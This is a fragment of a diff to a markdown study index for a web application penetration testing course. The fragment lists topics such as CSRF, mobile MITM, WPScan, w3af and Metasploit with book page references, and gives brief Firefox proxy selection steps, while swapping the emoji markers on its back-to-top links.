+[:point_up:][↑]
 
 542.5 CSRF, Logic Flaws and Advanced Tools
 ---
@@ -773,37 +782,37 @@ View the...
 ### CSRF
 - Book *2*, Pages *14-25*
 
-[:top:][↑]
+[:point_up:][↑]
 
 ### Mobile MITM
 - Book *2*, Pages *30-45*
 
-[:top:][↑]
+[:point_up:][↑]
 
 ### Python
 - Book *2*, Pages *58-64*
 
-[:top:][↑]
+[:point_up:][↑]
 
 ### WPScan
 - Book *2*, Pages *68-78*
 
-[:top:][↑]
+[:point_up:][↑]
 
 ### w3af
 - Book *2*, Pages *93-100*
 
-[:top:][↑]
+[:point_up:][↑]
 
 ### Metasploit
 - Book *2*, Pages *117-125*
 
-[:top:][↑]
+[:point_up:][↑]
 
 ### When Tools Fail
 - Book *2*, Pages *133-144*
 
-[:top:][↑]
+[:point_up:][↑]
 
 Common Tasks
 ---
@@ -818,12 +827,12 @@ Common Tasks
         - *Proxy Selector* > select *[proxy name]*
         - Visit the target site to prime the proxy with some traffic.
 
-[:top:][↑]
+[:point_up:][↑]
 
 ### Disabling a Proxy
 - Use **Firefox** > *Proxy Selector* > select *No Proxy*
 
-[:top:][↑]
+[:point_up:][↑]
 
 ---
 
